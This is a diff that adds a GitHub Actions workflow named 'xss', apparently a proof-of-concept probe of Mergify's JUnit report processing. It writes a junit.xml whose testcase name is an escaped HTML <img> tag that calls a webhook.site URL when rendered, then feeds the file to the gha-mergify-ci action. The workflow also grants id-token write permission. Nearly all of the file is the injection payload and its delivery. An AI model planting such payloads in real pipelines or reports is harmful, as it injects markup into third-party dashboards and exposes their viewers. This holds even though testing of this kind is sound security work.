@@ -1,0 +1,19 @@
+name: xss
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  x:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          cat > junit.xml <<'EOF'
+          <?xml version="1.0"?>
+          <testsuite name="s"><testcase classname="c" name="&lt;img src=&quot;https://webhook.site/b6af334a-c98d-4aab-9a9c-c1023ba4ab0e/xss-test-1&quot;&gt;" time="0.1"/></testsuite>
+          EOF
+      - uses: mergifyio/gha-mergify-ci@v25
+        with:
+          action: junit-process
+          report_path: junit.xml
